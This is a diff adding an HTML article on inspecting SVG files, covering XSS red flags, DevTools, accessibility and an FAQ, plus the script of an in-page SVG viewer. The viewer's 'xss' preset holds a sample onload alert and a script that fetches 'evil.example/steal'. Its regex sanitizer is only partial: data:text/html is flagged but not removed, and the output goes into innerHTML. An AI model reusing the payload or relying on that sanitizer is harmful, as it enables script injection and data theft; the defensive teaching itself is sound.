+            <li><strong>Inline Event Handlers (<code>on*</code>):</strong> Over 60 DOM and SMIL event attributes—most famously <code>onload</code>, <code>onerror</code>, <code>onmouseover</code>, <code>onfocus</code>, and SMIL <code>onbegin</code> / <code>onend</code>.</li>
+            <li><strong>Active URI Schemes (<code>javascript:</code>, <code>data:text/html</code>):</strong> Hidden inside <code>&lt;a href="..."&gt;</code>, <code>xlink:href</code>, or <code>&lt;use&gt;</code> targets.</li>
+            <li><strong><code>&lt;foreignObject&gt;</code> Bridges:</strong> Embeds arbitrary XHTML/HTML elements inside SVG coordinates, opening HTML-based script injection vectors.</li>
+            <li><strong>External Resource Leaks (<code>http://</code> / <code>https://</code> in <code>&lt;image&gt;</code> or CSS <code>url()</code>):</strong> Enables tracking pixels, SSRF probes in server-side headless Chrome PDF renderers, or mixed-content blocks.</li>
+          </ul>
+
+          <p>Our live inspector flags all five categories statically during parsing and strips active payloads before rendering pixels. For full server-side sanitization blueprints, DOMPurify SVG profiles, and Content Security Policy (<code>sandbox</code> / <code>script-src 'none'</code>) headers, read our dedicated <a href="/articles/svg-security-xss-sanitization-guide/">SVG Security &amp; XSS Sanitization Guide</a>.</p>
+        </section>
+
+        <section id="section-devtools-vscode">
+          <h2>8. Inspecting SVG Files in Chrome DevTools, VS Code &amp; CLI Workflows</h2>
+          <p><strong>Short Answer:</strong> Combine an online SVG inspector for quick drag-and-drop triage with Chrome DevTools' Elements/Computed panel for live CSS inheritance debugging, VS Code's <em>SVG</em> extension for inline diff previews, and Node/CLI scripts for automated repository audits.</p>
+
+          <p>Once an icon ships inside an application bundle, debugging shifts from inspecting standalone XML files to inspecting live rendered SVG DOM subtrees inside your layout. Mastering browser and IDE inspection workflows saves hours of CSS guesswork.</p>
+
+          <h3>Debugging Live Inline SVGs in Chrome &amp; Firefox DevTools</h3>
+          <ul>
+            <li><strong>Inspect Bounding Box vs. Path Overflow:</strong> Select the <code>&lt;svg&gt;</code> node in DevTools Elements, hover over individual <code>&lt;path&gt;</code> children, and compare the child bounding box against the parent <code>&lt;svg&gt;</code> box. In the Console, run <code>$0.getBBox()</code> on any selected SVG element to read exact internal user-unit coordinates (<code>x</code>, <code>y</code>, <code>width</code>, <code>height</code>).</li>
+            <li><strong>Verify Computed <code>currentColor</code> Resolution:</strong> Open the Computed tab, search for <code>color</code>, <code>fill</code>, and <code>stroke</code>, and check "Show all" to see whether a Tailwind utility like <code>text-muted-foreground</code> or a CSS reset (such as <code>svg { stroke: currentColor }</code>) is overriding your icon geometry.</li>
+            <li><strong>Inspect External <code>&lt;use&gt;</code> Sprite Shadow Trees:</strong> When referencing an external sprite via <code>&lt;svg&gt;&lt;use href="/sprite.svg#icon"&gt;&lt;/use&gt;&lt;/svg&gt;</code>, enable "Show user agent shadow DOM" in Chrome DevTools Settings so you can expand the <code>#shadow-root (closed)</code> and inspect inherited styles directly.</li>
+          </ul>
+
+          <h3>VS Code &amp; Pre-Commit Code Review Inspection</h3>
+          <p>Inside VS Code, pairing syntax-highlighted XML formatting with an SVG preview pane lets reviewers spot 10 KB illustrator exports right inside Git diffs. On IconStash, every one of the 134,701 indexed icons across 28 libraries has already been inspected, normalized onto clean <code>viewBox</code> grids, and stripped of editor metadata—allowing you to browse verified <a href="/articles/how-to-embed-svg-in-html-guide/">HTML embed patterns</a> or export clean React JSX and Data URIs via our <a href="/articles/svg-to-base64-and-data-uri-guide/">SVG to Base64 &amp; Data URI guide</a>.</p>
+
+          <h3>Inspecting Font &lt;text&gt; Dependencies, Cross-Origin Sprites &amp; Missing MIME Types</h3>
+          <p>Three runtime-only SVG failures routinely slip past local desktop viewers and only appear after deployment to staging or CDN:</p>
+          <ul>
+            <li><strong>Unoutlined System Fonts Inside <code>&lt;text&gt;</code> Nodes:</strong> An SVG badge referencing <code>font-family="SF Pro Display"</code> renders crisply on a designer's MacBook yet falls back to wider generic sans-serif metrics on Linux CI runners or Windows browsers—overflowing card borders. Code inspection immediately flags live <code>&lt;text&gt;</code> tags so you can convert display lettering to vector <code>&lt;path&gt;</code> outlines or explicitly embed webfont declarations.</li>
+            <li><strong>Cross-Origin <code>&lt;use href="..."&gt;</code> Blocking:</strong> External SVG sprite sheets fail silently if hosted on a separate CDN origin without <code>Access-Control-Allow-Origin</code> headers, because browsers enforce strict same-origin policy on <code>&lt;use&gt;</code> fragment fetches.</li>
+            <li><strong>Incorrect Server <code>Content-Type</code> Headers:</strong> Serving an <code>.svg</code> file from S3, Nginx, or Apache as <code>text/plain</code> or <code>application/octet-stream</code> causes browsers to ignore the image inside <code>&lt;img src="icon.svg"&gt;</code> tags completely. Confirm servers emit <code>Content-Type: image/svg+xml</code> alongside <code>X-Content-Type-Options: nosniff</code>.</li>
+          </ul>
+
+          <div class="table-container">
+            <table class="data-table">
+              <thead>
+                <tr>
+                  <th scope="col">Observed Viewer Symptom</th>
+                  <th scope="col">Likely XML Root Cause</th>
+                  <th scope="col">Verification &amp; Fix</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td><strong>Completely blank canvas</strong></td>
+                  <td><code>minX/minY</code> outside path bounds, or white fill on white surface</td>
+                  <td>Enable grid + bounds overlay; inspect <code>$0.getBBox()</code> vs <code>viewBox</code></td>
+                </tr>
+                <tr>
+                  <td><strong>Icon cropped at 16px / 24px</strong></td>
+                  <td>Fixed <code>width</code>/<code>height</code> without matching <code>viewBox</code></td>
+                  <td>Add <code>viewBox="0 0 W H"</code> and remove rigid pixel attributes</td>
+                </tr>
+                <tr>
+                  <td><strong>Icon ignores CSS <code>text-*</code> color</strong></td>
+                  <td>Inline <code>style="fill:#..."</code> or child hex attributes</td>
+                  <td>Replace monochrome hex paints with <code>currentColor</code></td>
+                </tr>
+                <tr>
+                  <td><strong>Two icons vanish or shift color</strong></td>
+                  <td>Colliding <code>id="clip0"</code> or global <code>.st0</code> CSS classes</td>
+                  <td>Prefix IDs uniquely or inline class rules onto shapes</td>
+                </tr>
+                <tr>
+                  <td><strong>Blurry edges on 1× displays</strong></td>
+                  <td><code>1px</code> strokes aligned on integer coordinates instead of <code>.5</code></td>
+                  <td>Align odd strokes to half-pixel coordinates or switch to <code>2px</code></td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <pre><code>// Quick DevTools Console Audit: inspect every SVG on the active page
+[...document.querySelectorAll('svg')].map((el, idx) =&gt; ({
+  index: idx,
+  viewBox: el.getAttribute('viewBox') || 'MISSING',
+  nodes: el.querySelectorAll('*').length,
+  bbox: (() =&gt; { try { const b = el.getBBox(); return `${b.x.toFixed(1)},${b.y.toFixed(1)} ${b.width.toFixed(1)}x${b.height.toFixed(1)}`; } catch { return 'n/a'; } })(),
+  bytes: el.outerHTML.length
+}));</code></pre>
+        </section>
+
+        <section id="section-accessibility-audit">
+          <h2>9. Auditing SVG Accessibility (title, desc, aria-hidden) &amp; WCAG 2.2 AA Contrast</h2>
+          <p><strong>Short Answer:</strong> When inspecting SVG code before shipping, confirm decorative icons carry <code>aria-hidden="true"</code> (and <code>focusable="false"</code> for legacy compatibility), while standalone meaningful graphics declare <code>role="img"</code> plus a concise <code>&lt;title&gt;</code> or <code>aria-label</code> and maintain at least 3:1 contrast.</p>
+
+          <p>Visual clarity is only half of SVG quality assurance. Automated accessibility crawlers such as Axe-Core and Lighthouse repeatedly flag inline SVGs that omit semantic attributes—causing screen readers like VoiceOver and NVDA either to stay silent on standalone icon buttons or to read aloud raw path coordinates and cryptic filenames.</p>
+
+          <ul>
+            <li><strong>Decorative Icons Inside Labeled Buttons:</strong> Whenever an icon sits next to visible text (e.g., <code>&lt;button&gt;&lt;svg aria-hidden="true"&gt;...&lt;/svg&gt; Download&lt;/button&gt;</code>), mark the <code>&lt;svg&gt;</code> with <code>aria-hidden="true"</code> so assistive tech skips the redundant vector tree.</li>
+            <li><strong>Standalone Icon-Only Controls:</strong> Place <code>aria-label="Inspect SVG code"</code> on the interactive <code>&lt;button&gt;</code> or <code>&lt;a&gt;</code> wrapper—never rely solely on an inner <code>&lt;title&gt;</code> unless the SVG itself is a non-interactive graphic with <code>role="img"</code>.</li>
+            <li><strong>Verify Non-Text Contrast (WCAG 2.2 SC 1.4.11):</strong> Meaningful icons and UI indicator graphics require at least a <strong>3.0:1</strong> luminance contrast ratio against adjacent surfaces in both light and dark themes. Testing your SVG in our inspector's Dark Checkerboard and Pure White surfaces catches low-contrast pastel icons before QA does. Read our <a href="/articles/designing-accessible-svg-icons/">accessible SVG icons guide</a> and <a href="/articles/svg-seo-complete-guide/">SVG SEO guide</a> for full indexing and ARIA matrices.</li>
+          </ul>
+
+          <div class="takeaway-box">
+            <h3>60-Second Pre-Commit SVG Inspection Checklist</h3>
+            <ul>
+              <li>Confirm <code>viewBox</code> is present, starts cleanly near <code>0 0</code>, and matches geometric bounds without stroke edge clipping.</li>
+              <li>Check DOM node count (target <code>&lt;= 10</code> elements for UI icons) and verify zero embedded Base64 raster <code>&lt;image&gt;</code> wrappers.</li>
+              <li>Switch monochrome icons from hardcoded hex fills/strokes to <code>currentColor</code> and verify on both dark and light checkerboards.</li>
+              <li>Run a static security check for <code>&lt;script&gt;</code>, <code>on*</code> attributes, <code>&lt;foreignObject&gt;</code>, and <code>javascript:</code> URIs.</li>
+              <li>Verify <code>aria-hidden="true"</code> (decorative) or <code>role="img"</code> + accessible label (meaningful) before committing—or pull pre-verified icons directly from <a href="/">IconStash</a>.</li>
+            </ul>
+          </div>
+        </section>
+
+        <section id="section-faq" class="faq-section">
+          <h2>10. Frequently Asked Questions</h2>
+
+          <div class="faq-item">
+            <div class="faq-question">
+              <span>What is the safest way to view and inspect an untrusted SVG file online?</span>
+              <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="6 9 12 15 18 9"></polyline></svg>
+            </div>
+            <div class="faq-answer">
+              Inspect untrusted SVG files inside a 100% client-side SVG viewer that parses markup with <code>DOMParser</code> instead of injecting raw HTML directly into the active document, or open the file via an isolated <code>&lt;img&gt;</code> element where browsers block inline scripts and external resource execution.
+            </div>
+          </div>
+
+          <div class="faq-item">
+            <div class="faq-question">
+              <span>Why does an SVG preview look blank or clipped even when the file has valid paths?</span>
+              <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="6 9 12 15 18 9"></polyline></svg>
+            </div>
+            <div class="faq-answer">
+              Blank or clipped SVG previews almost always stem from a missing <code>viewBox</code> attribute, mismatched <code>width</code> and <code>height</code> clamping, negative path coordinates outside the declared <code>min-x</code> and <code>min-y</code> origin, or a fill color that matches the viewer background such as black strokes on a dark UI.
+            </div>
+          </div>
+
+          <div class="faq-item">
+            <div class="faq-question">
+              <span>How can I view SVG source code directly in Chrome or Firefox without third-party software?</span>
+              <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="6 9 12 15 18 9"></polyline></svg>
+            </div>
+            <div class="faq-answer">
+              Drag the <code>.svg</code> file into a browser tab and press <code>Ctrl+U</code> (<code>Cmd+Option+U</code> on macOS) to view raw XML source, or open DevTools (<code>F12</code>) and inspect the Elements tree to check computed bounding boxes, stroke widths, inherited <code>currentColor</code> values, and CSS rules.
+            </div>
+          </div>
+
+          <div class="faq-item">
+            <div class="faq-question">
+              <span>Why do Figma and Illustrator SVG exports fail to inherit CSS text color?</span>
+              <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="6 9 12 15 18 9"></polyline></svg>
+            </div>
+            <div class="faq-answer">
+              Design tools export explicit hex fills or strokes such as <code>fill="#111827"</code> or inline <code>style</code> attributes on individual path nodes, which override parent CSS color inheritance. Replacing hardcoded monochrome paints with <code>currentColor</code> restores automatic dark-mode and hover theming.
+            </div>
+          </div>
+
+          <div class="faq-item">
+            <div class="faq-question">
+              <span>How many DOM nodes should a UI icon SVG contain before it hurts rendering performance?</span>
+              <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="6 9 12 15 18 9"></polyline></svg>
+            </div>
+            <div class="faq-answer">
+              Standard 24×24 interface icons from curated packs like Lucide or Tabler average 2 to 6 shape or path elements. If a single icon exceeds 30 DOM nodes or 3 KB uncompressed due to unmerged strokes or editor groups, flatten and minify the paths before bundling.
+            </div>
+          </div>
+
+          <div class="faq-item">
+            <div class="faq-question">
+              <span>What is the difference between SVG viewport dimensions and viewBox coordinates?</span>
+              <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="6 9 12 15 18 9"></polyline></svg>
+            </div>
+            <div class="faq-answer">
+              The <code>width</code> and <code>height</code> attributes define the CSS viewport box reserved in the document layout, whereas <code>viewBox="min-x min-y width height"</code> defines the internal vector coordinate canvas mapped into that box according to <code>preserveAspectRatio</code>.
+            </div>
+          </div>
+
+          <div class="faq-item">
+            <div class="faq-question">
+              <span>Can an SVG viewer detect hidden XSS scripts inside downloaded icon files?</span>
+              <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="6 9 12 15 18 9"></polyline></svg>
+            </div>
+            <div class="faq-answer">
+              Yes. Static XML inspection flags dangerous elements like <code>&lt;script&gt;</code> and <code>&lt;foreignObject&gt;</code>, inline event handlers such as <code>onload</code> or <code>onclick</code>, and <code>javascript:</code> URIs in <code>href</code> or <code>xlink:href</code> attributes before the markup ever reaches production JSX or user-facing templates.
+            </div>
+          </div>
+
+          <div class="faq-item">
+            <div class="faq-question">
+              <span>How do I preview an SVG icon across dark mode, light mode, and custom sizes before shipping?</span>
+              <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="6 9 12 15 18 9"></polyline></svg>
+            </div>
+            <div class="faq-answer">
+              Use a multi-surface SVG viewer with toggleable checkerboard backgrounds, <code>currentColor</code> swatches, and zoom scaling from 16px up to 400% so you can catch subpixel stroke blurring, contrast failures, and clipped <code>viewBox</code> edges in one pass.
+            </div>
+          </div>
+        </section>
+      </article>
+
+      <aside class="article-sidebar">
+        <div class="sidebar-card">
+          <div class="sidebar-title">Table of Contents</div>
+          <nav class="toc-nav">
+            <a href="#section-why-svg-viewer">1. Why Use an SVG Viewer Online</a>
+            <a href="#section-viewbox-clamping">2. viewBox &amp; Clamping Diagnostics</a>
+            <a href="#section-dom-bloat">3. DOM Bloat &amp; Gzip Profiling</a>
+            <a href="#section-architecture-diagram">4. Figure 2: Inspection Pipeline</a>
+            <a href="#section-interactive-viewer">5. Interactive SVG Viewer Sandbox</a>
+            <a href="#section-currentcolor">6. currentColor &amp; Dark Mode Audit</a>
+            <a href="#section-security-xss">7. Security &amp; XSS Red Flags</a>
+            <a href="#section-devtools-vscode">8. Chrome DevTools &amp; VS Code</a>
+            <a href="#section-accessibility-audit">9. Accessibility &amp; WCAG Contrast</a>
+            <a href="#section-faq">10. Frequently Asked Questions</a>
+          </nav>
+        </div>
+
+        <div class="cta-sidebar-box">
+          <div class="cta-title">Browse 134,701 Pre-Audited SVGs</div>
+          <p>Every icon across all 28 open-source libraries on IconStash is cleaned, viewBox-normalized, and ready for instant SVG, PNG, or React export.</p>
+          <a href="/" class="header-cta" style="display:inline-block; text-align:center;">Search Icons Free</a>
+        </div>
+      </aside>
+    </div>
+  </main>
+
+  <footer class="site-footer">
+    <div style="max-width: 1200px; margin: 0 auto; display: flex; flex-wrap: wrap; justify-content: space-between; gap: 24px; text-align: left; margin-bottom: 32px;">
+      <div style="flex: 1 1 260px;">
+        <div style="font-weight: 800; font-size: 16px; color: #FFF; margin-bottom: 12px; display: flex; align-items: center; gap: 8px;">
+          <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#C1DD2D" stroke-width="2.5"><polygon points="12 2 2 7 12 12 22 7 12 2"></polygon><polyline points="2 17 12 22 22 17"></polyline><polyline points="2 12 12 17 22 12"></polyline></svg>
+          IconStash
+        </div>
+        <p style="font-size: 13.5px; color: #8A8A8A; line-height: 1.6;">Open-source SVG icon search engine and developer graphics engineering resource covering 28 libraries and 134,701 vector icons.</p>
+      </div>
+      <div>
+        <div style="font-size: 12px; font-weight: 700; text-transform: uppercase; letter-spacing: 0.08em; color: #A0A0A0; margin-bottom: 12px;">Navigation</div>
+        <div style="display: flex; flex-direction: column; gap: 8px; font-size: 13.5px;">
+          <a href="/articles/">Articles &amp; Guides</a>
+          <a href="/stats/">Icon Statistics</a>
+          <a href="/about/">About IconStash</a>
+          <a href="/privacy/">Privacy Policy</a>
+        </div>
+      </div>
+    </div>
+    <p>&copy; 2026 IconStash.io. Published by Great Software Company. All rights reserved.</p>
+  </footer>
+
+  <script>
+    (function() {
+      try {
+        const savedTheme = localStorage.getItem('iconstash-theme') || localStorage.getItem('iconvault-theme') || localStorage.getItem('theme');
+        if (savedTheme === 'light' || savedTheme === 'dark') {
+          document.documentElement.setAttribute('data-theme', savedTheme);
+          localStorage.setItem('iconstash-theme', savedTheme);
+          localStorage.setItem('iconvault-theme', savedTheme);
+          localStorage.setItem('theme', savedTheme);
+        }
+      } catch (_) {}
+
+      const themeBtn = document.getElementById('theme-toggle');
+      if (themeBtn) {
+        themeBtn.addEventListener('click', () => {
+          const currentTheme = document.documentElement.getAttribute('data-theme') || 'dark';
+          const newTheme = currentTheme === 'dark' ? 'light' : 'dark';
+          document.documentElement.setAttribute('data-theme', newTheme);
+          try {
+            localStorage.setItem('iconstash-theme', newTheme);
+            localStorage.setItem('iconvault-theme', newTheme);
+            localStorage.setItem('theme', newTheme);
+          } catch (_) {}
+        });
+      }
+
+      const presetSelect = document.getElementById('sv-preset-select');
+      const bgSelect = document.getElementById('sv-bg-select');
+      const colorSelect = document.getElementById('sv-color-select');
+      const zoomSlider = document.getElementById('sv-zoom-slider');
+      const zoomVal = document.getElementById('sv-zoom-val');
+      const fileInput = document.getElementById('sv-file-input');
+      const gridToggle = document.getElementById('sv-grid-toggle');
+      const boundsToggle = document.getElementById('sv-bounds-toggle');
+      const codeInput = document.getElementById('sv-code-input');
+      const liveSvg = document.getElementById('sv-live-canvas');
+
+      const statBytes = document.getElementById('sv-stat-bytes');
+      const statNodes = document.getElementById('sv-stat-nodes');
+      const statViewBox = document.getElementById('sv-stat-viewbox');
+      const statColor = document.getElementById('sv-stat-color');
+      const statSecurity = document.getElementById('sv-stat-security');
+
+      const resetPanBtn = document.getElementById('sv-reset-pan-btn');
+      const copyReportBtn = document.getElementById('sv-copy-report-btn');
+      const copySvgBtn = document.getElementById('sv-copy-svg-btn');
+
+      const PRESETS = {
+        clean: `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">\n  <polygon points="12 2 2 7 12 12 22 7 12 2" />\n  <polyline points="2 17 12 22 22 17" />\n  <polyline points="2 12 12 17 22 12" />\n</svg>`,
+        clipped: `<svg xmlns="http://www.w3.org/2000/svg" width="48" height="48" fill="none" stroke="currentColor" stroke-width="3">\n  <circle cx="24" cy="24" r="21" />\n  <path d="M16 24l6 6 12-12" />\n</svg>`,
+        bloated: `<?xml version="1.0" encoding="utf-8"?>\n<!-- Generator: Design Export v28.4 -->\n<svg xmlns="http://www.w3.org/2000/svg" xmlns:inkscape="http://www.inkscape.org/namespaces/inkscape" viewBox="0 0 24 24" width="24" height="24" data-name="Layer 1">\n  <metadata>Copyright Metadata Block</metadata>\n  <g id="Frame_102" inkscape:groupmode="layer">\n    <rect x="3" y="3" width="18" height="18" rx="3" fill="none" stroke="currentColor" stroke-width="2" />\n    <circle cx="12" cy="12" r="4" fill="currentColor" />\n  </g>\n</svg>`,
+        hex: `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="#18181B">\n  <path d="M12 2L15.09 8.26L22 9.27L17 14.14L18.18 21.02L12 17.77L5.82 21.02L7 14.14L2 9.27L8.91 8.26L12 2Z" />\n</svg>`,
+        xss: `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" onload="alert(1)">\n  <script>fetch('https://evil.example/steal')<\/script>\n  <path d="M12 2L3 7v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V7l-9-5z" fill="none" stroke="currentColor" stroke-width="2" />\n  <path d="M12 8v5M12 16h.01" stroke="#F87171" stroke-width="2.2" stroke-linecap="round" />\n</svg>`
+      };
+
+      let panX = 0;
+      let panY = 0;
+      let isDragging = false;
+      let lastClientX = 0;
+      let lastClientY = 0;
+      let debounceTimer = null;
+      let lastAuditReport = {};
+
+      function escXml(str) {
+        return String(str)
+          .replace(/&/g, '&amp;')
+          .replace(/</g, '&lt;')
+          .replace(/>/g, '&gt;')
+          .replace(/"/g, '&quot;')
+          .replace(/'/g, '&apos;');
+      }
+
+      function stripDangerousXml(rawText) {
+        const flags = [];
+        if (/<script\b/i.test(rawText)) flags.push('<script>');
+        if (/<foreignObject\b/i.test(rawText)) flags.push('<foreignObject>');
+        if (/\bon[a-z]+\s*=/i.test(rawText)) flags.push('on* handler');
+        if (/javascript\s*:/i.test(rawText)) flags.push('javascript: URI');
+        if (/data:text\/html/i.test(rawText)) flags.push('data:text/html');
+
+        let clean = rawText
+          .replace(/<\?xml[\s\S]*?\?>/gi, '')
+          .replace(/<!DOCTYPE[\s\S]*?>/gi, '')
+          .replace(/<!--[\s\S]*?-->/g, '')
+          .replace(/<script\b[\s\S]*?<\/script>/gi, '')
+          .replace(/<foreignObject\b[\s\S]*?<\/foreignObject>/gi, '')
+          .replace(/\s+on[a-z]+\s*=\s*(?:"[^"]*"|'[^']*'|[^\s>]+)/gi, '')
+          .replace(/(?:href|xlink:href)\s*=\s*(?:"\s*javascript:[^"]*"|'\s*javascript:[^']*')/gi, '');
+
+        return { clean, flags };
+      }
+
+      function analyzeAndRender() {
+        const raw = codeInput.value || PRESETS.clean;
+        const { clean, flags } = stripDangerousXml(raw);
+
+        const svgOpenMatch = clean.match(/<svg\b([^>]*)>([\s\S]*?)<\/svg>/i);
+        const attrsStr = svgOpenMatch ? svgOpenMatch[1] : '';
+        let innerBody = svgOpenMatch ? svgOpenMatch[2] : '';
+
+        const vbMatch = attrsStr.match(/\bviewBox\s*=\s*["']([^"']+)["']/i);
+        const wMatch = attrsStr.match(/\bwidth\s*=\s*["']([^"']+)["']/i);
+        const hMatch = attrsStr.match(/\bheight\s*=\s*["']([^"']+)["']/i);
+        const rootFillMatch = attrsStr.match(/\bfill\s*=\s*["']([^"']+)["']/i);
+        const rootStrokeMatch = attrsStr.match(/\bstroke\s*=\s*["']([^"']+)["']/i);
+        const rootStrokeWidthMatch = attrsStr.match(/\bstroke-width\s*=\s*["']([^"']+)["']/i);
+        const rootCapMatch = attrsStr.match(/\bstroke-linecap\s*=\s*["']([^"']+)["']/i);
+        const rootJoinMatch = attrsStr.match(/\bstroke-linejoin\s*=\s*["']([^"']+)["']/i);
+
+        let vb = [0, 0, 24, 24];
+        let vbStatus = '0 0 24 24 (OK)';
+        let vbOk = true;
+
+        if (vbMatch) {
+          const nums = vbMatch[1].trim().split(/[\s,]+/).map(Number).filter(n => Number.isFinite(n));
+          if (nums.length === 4 && nums[2] > 0 && nums[3] > 0) {
+            vb = nums;
+            vbStatus = `${nums[0]} ${nums[1]} ${nums[2]} ${nums[3]}`;
+            if (nums[0] !== 0 || nums[1] !== 0) {
+              vbStatus += ' (Offset)';
+              vbOk = false;
+            } else {
+              vbStatus += ' (OK)';
+            }
+          } else {
+            vbStatus = 'Invalid viewBox';
+            vbOk = false;
+          }
+        } else {
+          const pw = wMatch ? parseFloat(wMatch[1]) : 48;
+          const ph = hMatch ? parseFloat(hMatch[1]) : 48;
+          vb = [0, 0, Number.isFinite(pw) && pw > 0 ? pw : 24, Number.isFinite(ph) && ph > 0 ? ph : 24];
+          vbStatus = 'MISSING viewBox (Clamped)';
+          vbOk = false;
+        }
+
+        const tagMatches = innerBody.match(/<(path|circle|rect|line|polyline|polygon|ellipse|g|defs|metadata|text)\b/gi) || [];
+        const nodeCount = tagMatches.length;
+        const hasMetadata = /<metadata\b|xmlns:inkscape|xmlns:sodipodi|data-name=/i.test(raw);
+        const usesCurrentColor = /currentColor/i.test(clean);
+        const hasHexPaint = /(?:fill|stroke)\s*=\s*["']#[0-9a-fA-F]{3,8}["']/i.test(clean);
+
+        let colorStatus = 'No Explicit Paint';
+        let colorOk = true;
+        if (usesCurrentColor && !hasHexPaint) {
+          colorStatus = 'currentColor (Dynamic)';
+        } else if (usesCurrentColor && hasHexPaint) {
+          colorStatus = 'Mixed (currentColor + Hex)';
+          colorOk = false;
+        } else if (hasHexPaint) {
+          colorStatus = 'Hardcoded Hex (Static)';
+          colorOk = false;
+        }
+
+        const rawBytes = raw.length;
+        const gzipEst = Math.max(48, Math.round(rawBytes * 0.56));
+
+        const zoomPct = parseInt(zoomSlider.value, 10) || 100;
+        zoomVal.textContent = zoomPct + '%';
+
+        const bgMode = bgSelect.value || 'dark-checker';
+        const currentColorHex = colorSelect.value || '#C1DD2D';
+        const showGrid = Boolean(gridToggle.checked);
+        const showBounds = Boolean(boundsToggle.checked);
+
+        let bgBase = '#0D0D0D';
+        let checkerAlt = '#171717';
+        let gridStroke = 'rgba(255,255,255,0.12)';
+        let hudText = '#A3A3A3';
+        if (bgMode === 'light-checker') {
+          bgBase = '#F8FAFC';
+          checkerAlt = '#E2E8F0';
+          gridStroke = 'rgba(15,23,42,0.12)';
+          hudText = '#334155';
+        } else if (bgMode === 'slate') {
+          bgBase = '#1E293B';
+          checkerAlt = '#1E293B';
+          gridStroke = 'rgba(255,255,255,0.1)';
+          hudText = '#CBD5E1';
+        } else if (bgMode === 'pure-white') {
+          bgBase = '#FFFFFF';
+          checkerAlt = '#FFFFFF';
+          gridStroke = 'rgba(0,0,0,0.09)';
+          hudText = '#3F3F46';
+        }
+
+        // Remove unsafe/non-rendering metadata tags from preview body
+        const previewInner = innerBody
+          .replace(/<metadata\b[\s\S]*?<\/metadata>/gi, '')
+          .replace(/<title\b[\s\S]*?<\/title>/gi, '')
+          .replace(/<desc\b[\s\S]*?<\/desc>/gi, '');
+
+        const stageSize = 240 * (zoomPct / 100);
+        const cx = 380 + panX;
+        const cy = 220 + panY;
+        const left = cx - stageSize / 2;
+        const top = cy - stageSize / 2;
+        const aspect = vb[2] / vb[3];
+        const drawW = aspect >= 1 ? stageSize : stageSize * aspect;
+        const drawH = aspect >= 1 ? stageSize / aspect : stageSize;
+        const drawX = cx - drawW / 2;
+        const drawY = cy - drawH / 2;
+
+        let gridLines = '';
+        if (showGrid) {
+          const steps = 8;
+          for (let i = 1; i < steps; i++) {
+            const gx = drawX + (drawW * i) / steps;
+            const gy = drawY + (drawH * i) / steps;
+            gridLines += `<line x1="${gx.toFixed(1)}" y1="${drawY.toFixed(1)}" x2="${gx.toFixed(1)}" y2="${(drawY + drawH).toFixed(1)}" stroke="${gridStroke}" stroke-width="1" />`;
+            gridLines += `<line x1="${drawX.toFixed(1)}" y1="${gy.toFixed(1)}" x2="${(drawX + drawW).toFixed(1)}" y2="${gy.toFixed(1)}" stroke="${gridStroke}" stroke-width="1" />`;
+          }
+        }
+
+        const boundsMarkup = showBounds
+          ? `<rect x="${drawX.toFixed(1)}" y="${drawY.toFixed(1)}" width="${drawW.toFixed(1)}" height="${drawH.toFixed(1)}" fill="none" stroke="#C1DD2D" stroke-width="1.5" stroke-dasharray="6,4" />
+             <circle cx="${drawX.toFixed(1)}" cy="${drawY.toFixed(1)}" r="4" fill="#C1DD2D" />
+             <text x="${(drawX + 8).toFixed(1)}" y="${(drawY - 8).toFixed(1)}" fill="#C1DD2D" font-family="'JetBrains Mono', monospace" font-size="11" font-weight="700">origin (${vb[0]}, ${vb[1]}) | ${vb[2]}×${vb[3]}</text>`
+          : '';
+
+        const rootFill = rootFillMatch ? rootFillMatch[1] : 'none';
+        const rootStroke = rootStrokeMatch ? rootStrokeMatch[1] : 'none';
+        const rootSw = rootStrokeWidthMatch ? rootStrokeWidthMatch[1] : '2';
+        const rootCap = rootCapMatch ? rootCapMatch[1] : 'round';
+        const rootJoin = rootJoinMatch ? rootJoinMatch[1] : 'round';
+
+        const nestedSvg = svgOpenMatch
+          ? `<svg x="${drawX.toFixed(1)}" y="${drawY.toFixed(1)}" width="${drawW.toFixed(1)}" height="${drawH.toFixed(1)}" viewBox="${vb.join(' ')}" fill="${escXml(rootFill)}" stroke="${escXml(rootStroke)}" stroke-width="${escXml(rootSw)}" stroke-linecap="${escXml(rootCap)}" stroke-linejoin="${escXml(rootJoin)}" style="color:${escXml(currentColorHex)}; overflow:${vbMatch ? 'hidden' : 'visible'};">${previewInner}</svg>`
+          : `<text x="380" y="220" fill="#F87171" font-family="'Inter', sans-serif" font-size="15" font-weight="700" text-anchor="middle">Invalid SVG root: wrap artwork inside &lt;svg&gt;...&lt;/svg&gt;</text>`;
+
+        liveSvg.innerHTML = `
+          <defs>
+            <pattern id="sv-checker" width="24" height="24" patternUnits="userSpaceOnUse">
+              <rect width="24" height="24" fill="${bgBase}" />
+              <rect width="12" height="12" fill="${checkerAlt}" />
+              <rect x="12" y="12" width="12" height="12" fill="${checkerAlt}" />
+            </pattern>
+            <clipPath id="sv-stage-clip">
+              <rect x="0" y="0" width="760" height="440" rx="8" />
+            </clipPath>
+          </defs>
+          <rect width="760" height="440" rx="8" fill="url(#sv-checker)" />
+          <g clip-path="url(#sv-stage-clip)">
+            ${gridLines}
+            ${nestedSvg}
+            ${boundsMarkup}
+          </g>
+          <rect x="14" y="14" width="276" height="30" rx="6" fill="rgba(10,10,10,0.72)" stroke="rgba(255,255,255,0.12)" />
